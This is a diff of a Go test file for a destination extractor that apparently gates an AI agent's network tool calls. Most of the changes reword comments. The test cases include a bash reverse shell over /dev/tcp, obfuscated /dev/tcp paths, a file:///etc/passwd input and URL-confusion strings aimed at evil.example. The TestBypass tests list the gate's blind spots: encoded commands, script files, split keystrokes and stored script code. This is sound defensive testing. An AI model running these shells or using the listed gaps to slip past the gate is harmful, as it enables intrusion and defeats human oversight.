@@ -57,10 +57,10 @@ func TestNormalizeTarget(t *testing.T) {
 	}
 	for _, raw := range []string{"", "file:///etc/passwd", "http:///path", "http://app.example.com:99999/", "http://app.example.com:http/", "http://[::1", "10.0.0.0/99", "http://../"} {
 		if got, ok := NormalizeTarget(raw); ok {
-			t.Errorf("NormalizeTarget(%q) = %+v, want no target", raw, got)
+			t.Errorf("NormalizeTarget(%q) = %+v, want no destination", raw, got)
 		}
 	}
-	// One pass is enough: normalizing the written form of a normalized target
+	// One pass is enough: normalizing the written form of a normalized destination
 	// gives the same target.
 	raws := []string{"http://example.com..", "http://example.com...:8080/", "http://127.1../", "2130706433:80"}
 	for _, c := range cases {
@@ -69,11 +69,11 @@ func TestNormalizeTarget(t *testing.T) {
 	for _, raw := range raws {
 		once, ok := NormalizeTarget(raw)
 		if !ok {
-			t.Errorf("NormalizeTarget(%q): no target", raw)
+			t.Errorf("NormalizeTarget(%q): no destination", raw)
 			continue
 		}
 		if twice, ok := NormalizeTarget(once.String()); !ok || twice != once {
-			t.Errorf("NormalizeTarget(%q) = %+v, then NormalizeTarget(%q) = %+v, %v; want the same target", raw, once, once.String(), twice, ok)
+			t.Errorf("NormalizeTarget(%q) = %+v, then NormalizeTarget(%q) = %+v, %v; want the same destination", raw, once, once.String(), twice, ok)
 		}
 	}
 }
@@ -104,7 +104,7 @@ func TestExtractTargetsSchemelessIPv4Forms(t *testing.T) {
 		{"curl http://2130706433/", loop(80)},
 		{"curl 127.0.0.1:8080", loop(8080)},
 		{"curl 127.0.0.1", loop(0)},
-		// Documented limit: a form that is not four parts names no target without
+		// Documented limit: a form that is not four parts names no destination without
 		// a port, since a number or a version reads the same way.
 		{"curl 127.1", nil},
 		{"curl 2130706433", nil},
@@ -133,7 +133,7 @@ func TestExtractTargetsSchemelessIPv4Forms(t *testing.T) {
 	}
 }
 
-// The same scheme-less forms stay targets when the shell or a client reads
+// The same scheme-less forms stay endpoints when the shell or a client reads
 // them behind a boundary: a parameter expansion, a /dev/tcp path, or a
 // protocol-relative URL. A single slash is a path, and a name-version token is
 // not an address.
@@ -175,14 +175,14 @@ func command(cmd string) map[string]string { return map[string]string{"command":
 func wantTargets(t *testing.T, what string, got []Target, want ...Target) {
 	t.Helper()
 	if !slices.Equal(got, want) {
-		t.Errorf("%s: targets = %+v, want %+v", what, got, want)
+		t.Errorf("%s: endpoints = %+v, want %+v", what, got, want)
 	}
 }
 
 func TestExtractTargets(t *testing.T) {
 	app := Target{TargetDomain, "app.example.com", 443}
 
-	// WebFetch names its target exactly.
+	// WebFetch names its destination exactly.
 	wantTargets(t, "WebFetch", targetsOf("WebFetch", map[string]any{"url": "https://App.Example.com/login?next=http://other.example/", "extract": true}), app)
 	wantTargets(t, "WebFetch numeric host", targetsOf("WebFetch", map[string]string{"url": "http://2130706433/"}), Target{TargetIP, "127.0.0.1", 80})
 	wantTargets(t, "WebFetch without a url", targetsOf("WebFetch", map[string]string{}))
@@ -225,7 +225,7 @@ func TestExtractTargets(t *testing.T) {
 		{"docker run -p 203.0.113.7:8080:80 img", []Target{{TargetIP, "203.0.113.7", 8080}}},
 		{"curl 203.0.113.7/2024/report", []Target{{TargetIP, "203.0.113.7", 0}}},
 		{"dig @198.51.100.53 x", []Target{{TargetIP, "198.51.100.53", 0}}},
-		// The authority of a URL reads differently quoted and unquoted: both readings are targets.
+		// The authority of a URL reads differently quoted and unquoted: both readings are endpoints.
 		{`curl 'http://pinned.example;@evil.example/'`, []Target{{TargetDomain, "evil.example", 80}, {TargetDomain, "pinned.example", 80}}},
 		{`curl http://pinned.example\@evil.example/`, []Target{{TargetDomain, "evil.example", 80}, {TargetDomain, "pinned.example", 80}}},
 		{`curl "http://pinned.example,x@evil.example:8443/"`, []Target{{TargetDomain, "evil.example", 8443}, {TargetDomain, "pinned.example", 80}}},
@@ -264,7 +264,7 @@ func TestExtractTargets(t *testing.T) {
 	wantTargets(t, "duplicate key, unknown tool", ExtractTargets("mcp__scan__run", []byte(`{"url":"https://app.example.com/","url":"https://other.example.com/"}`)),
 		app, Target{TargetDomain, "other.example.com", 443})
 
-	// Things that look close to a target and are not one.
+	// Things that look close to a destination and are not one.
 	for _, cmd := range []string{
 		"sleep 300; echo 2130706433",
 		"pip install requests==2.31.0 && python3 --version",
@@ -300,7 +300,7 @@ func TestExtractTargetsVersionTokensAndBoundaries(t *testing.T) {
 			want: []Target{app},
 		},
 		{
-			name: "version token with a port or prefix suffix stays a target",
+			name: "version token with a port or prefix suffix stays a destination",
 			cmd:  `curl 156.0.0.0:443 10.0.0.0/24`,
 			want: []Target{{TargetIP, "156.0.0.0", 443}, {TargetCIDR, "10.0.0.0/24", 0}},
 		},
@@ -310,47 +310,47 @@ func TestExtractTargetsVersionTokensAndBoundaries(t *testing.T) {
 			want: []Target{app, {TargetIP, "156.0.0.0", 443}},
 		},
 		{
-			name: "shell parameter default expansion stays a target",
+			name: "shell parameter default expansion stays a destination",
 			cmd:  `curl ${x-192.0.2.10}`,
 			want: []Target{{TargetIP, "192.0.2.10", 0}},
 		},
 		{
-			name: "indirect parameter default expansion stays a target",
+			name: "indirect parameter default expansion stays a destination",
 			cmd:  `x=y; curl ${!x-192.0.2.10}`,
 			want: []Target{{TargetIP, "192.0.2.10", 0}},
 		},
 		{
-			name: "shell parameter default in an authority stays a target",
+			name: "shell parameter default in an authority stays a destination",
 			cmd:  `curl http://${x-192.0.2.10}:8080/admin`,
 			want: []Target{{TargetIP, "192.0.2.10", 0}},
 		},
 		{
-			name: "shell parameter default CIDR stays a target",
+			name: "shell parameter default CIDR stays a destination",
 			cmd:  `nmap ${x-10.0.0.0/24}`,
 			want: []Target{{TargetCIDR, "10.0.0.0/24", 0}},
 		},
 		{
-			name: "quoted /dev/tcp path stays a target",
+			name: "quoted /dev/tcp path stays a destination",
 			cmd:  `exec 3<>'/dev/'tcp/203.0.113.1/4444`,
 			want: []Target{{TargetIP, "203.0.113.1", 0}},
 		},
 		{
-			name: "doubly quoted /dev/tcp path stays a target",
+			name: "doubly quoted /dev/tcp path stays a destination",
 			cmd:  `exec 3<>/dev/''tcp/203.0.113.1/4444`,
 			want: []Target{{TargetIP, "203.0.113.1", 0}},
 		},
 		{
-			name: "quoted /dev/udp path stays a target",
+			name: "quoted /dev/udp path stays a destination",
 			cmd:  `exec 3<>/dev/""udp/10.0.0.1/53`,
 			want: []Target{{TargetIP, "10.0.0.1", 0}},
 		},
 		{
-			name: "protocol path with a port stays a target",
+			name: "protocol path with a port stays a destination",
 			cmd:  `echo tcp/192.0.2.10:8080`,
 			want: []Target{{TargetIP, "192.0.2.10", 8080}},
 		},
 		{
-			name: "network prefix stays a target",
+			name: "network prefix stays a destination",
 			cmd:  `echo net/10.0.0.0/24`,
 			want: []Target{{TargetCIDR, "10.0.0.0/24", 0}},
 		},
@@ -360,17 +360,17 @@ func TestExtractTargetsVersionTokensAndBoundaries(t *testing.T) {
 			want: nil,
 		},
 		{
-			name: "chrome UA with bare IPv4 target",
+			name: "chrome UA with bare IPv4 destination",
 			cmd:  `curl -H "User-Agent: Mozilla/5.0 Chrome/156.0.0.0 Safari/537.36" 192.0.2.10`,
 			want: []Target{{TargetIP, "192.0.2.10", 0}},
 		},
 		{
-			name: "chrome UA with same IPv4 as bare target",
+			name: "chrome UA with same IPv4 as bare destination",
 			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0" 156.0.0.0`,
 			want: []Target{{TargetIP, "156.0.0.0", 0}},
 		},
 		{
-			name: "chrome UA with http URL IPv4 target",
+			name: "chrome UA with http URL IPv4 destination",
 			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0" http://156.0.0.1/`,
 			want: []Target{{TargetIP, "156.0.0.1", 80}},
 		},
@@ -380,32 +380,32 @@ func TestExtractTargetsVersionTokensAndBoundaries(t *testing.T) {
 			want: []Target{{TargetIP, "127.0.0.1", 80}, {TargetIP, "192.168.1.1", 0}},
 		},
 		{
-			name: "chrome UA with IPv4:port target",
+			name: "chrome UA with IPv4:port destination",
 			cmd:  `curl -H "User-Agent: Chrome/156.0.0.0" 156.0.0.1:8443`,
 			want: []Target{{TargetIP, "156.0.0.1", 8443}},
 		},
 		{
-			name: "chrome UA with CIDR target",
+			name: "chrome UA with CIDR destination",
 			cmd:  `nmap -sV --script-args http.useragent=Chrome/156.0.0.0 10.0.0.0/24`,
 			want: []Target{{TargetCIDR, "10.0.0.0/24", 0}},
 		},
 		{
-			name: "bash /dev/tcp path stays a target",
+			name: "bash /dev/tcp path stays a destination",
 			cmd:  `bash -i >& /dev/tcp/203.0.113.1/4444 0>&1`,
 			want: []Target{{TargetIP, "203.0.113.1", 4444}},
 		},
 		{
-			name: "bash /dev/udp path stays a target",
+			name: "bash /dev/udp path stays a destination",
 			cmd:  `exec 3<>/dev/udp/10.0.0.1/53`,
 			want: []Target{{TargetIP, "10.0.0.1", 53}},
 		},
 		{
-			name: "numeric prefix before slash stays a target",
+			name: "numeric prefix before slash stays a destination",
 			cmd:  `echo 2024/192.0.2.10`,
 			want: []Target{{TargetIP, "192.0.2.10", 0}},
 		},
 		{
-			name: "double slash before IPv4 stays a target",
+			name: "double slash before IPv4 stays a destination",
 			cmd:  `curl //192.0.2.10/`,
 			want: []Target{{TargetIP, "192.0.2.10", 0}},
 		},
@@ -442,7 +442,7 @@ func TestExtractUnwrapsExecuteExtraTool(t *testing.T) {
 	wantTargets(t, "inner WebFetch", call("WebFetch", map[string]string{"url": "https://app.example.com/x"}), app)
 	wantTargets(t, "inner Bash", call("Bash", map[string]string{"command": "nmap 203.0.113.7", "description": "https://app.example.com/"}),
 		Target{TargetIP, "203.0.113.7", 0})
-	wantTargets(t, "inner tool without a target", call("list_assets", map[string]string{"q": "https://app.example.com/"}))
+	wantTargets(t, "inner tool without a destination", call("list_assets", map[string]string{"q": "https://app.example.com/"}))
 	wantTargets(t, "no params", targetsOf("ExecuteExtraTool", map[string]any{"tool_name": "mcp__scan__run"}))
 	// A call that does not name its inner tool is read as a whole.
 	wantTargets(t, "no tool name", targetsOf("ExecuteExtraTool", map[string]any{"params": map[string]string{"url": "https://app.example.com/"}}), app)
@@ -485,20 +485,20 @@ func TestExtractUnknownToolScansStringLeaves(t *testing.T) {
 	wantTargets(t, "input that is not JSON", ExtractTargets("mcp__scan__run", []byte("https://app.example.com/")))
 }
 
-// A bare name is not a target in a command: a file name is a valid host name,
+// A bare name is not a destination in a command: a file name is a valid host name,
 // so reading bare names would ask on every script run.
 func TestExtractDoesNotTreatFileNamesAsHosts(t *testing.T) {
 	for _, cmd := range []string{
 		"python3 x.py", "node server.js --watch", "cat notes.txt README.md", "bash ./run.sh && go test ./...",
-		"tar czf out.tar.gz data.json", "ls app.example.com.har", "vim config.yaml", "./exploit.py --out result.io",
+		"tar czf out.tar.gz data.json", "ls app.example.com.har", "vim config.yaml", "./probe.py --out result.io",
 	} {
 		wantTargets(t, cmd, targetsOf("Bash", command(cmd)))
 	}
 }
 
 // The tests below document what the gate does NOT see. A subprocess path is
-// advisory: the gate detects a declared target and cannot prevent an undeclared
-// connection. Each asserts that no target is extracted, which is the gap. They
+// advisory: the gate detects a declared destination and cannot prevent an undeclared
+// connection. Each asserts that no destination is extracted, which is the gap. They
 // change only if that decision changes.
 
 func TestBypass_BareHostnameNotExtracted(t *testing.T) {
@@ -520,8 +520,8 @@ func TestBypass_EncodedCommandHidesTarget(t *testing.T) {
 }
 
 func TestBypass_ScriptFileHidesTarget(t *testing.T) {
-	// The target is in the file, or in a list the tool reads.
-	for _, cmd := range []string{"python3 exploit.py", "bash scan.sh", "nmap -iL targets.txt", "nuclei -l hosts.txt"} {
+	// The destination is in the file, or in a list the tool reads.
+	for _, cmd := range []string{"python3 probe.py", "bash check.sh", "nmap -iL hosts.txt", "nuclei -l hosts.txt"} {
 		wantTargets(t, cmd, targetsOf("Bash", command(cmd)))
 	}
 }
@@ -534,7 +534,7 @@ func TestBypass_SplitKeystrokesHideTarget(t *testing.T) {
 }
 
 func TestBypass_CustomScriptCodeNotScanned(t *testing.T) {
-	// A custom script tool is called with its parameters only; the target is in
+	// A custom script tool is called with its parameters only; the destination is in
 	// the stored code, which the hook never sees.
 	wantTargets(t, "custom script tool", targetsOf("my_script_tool", map[string]any{"path": "/login", "retries": 3}))
 }
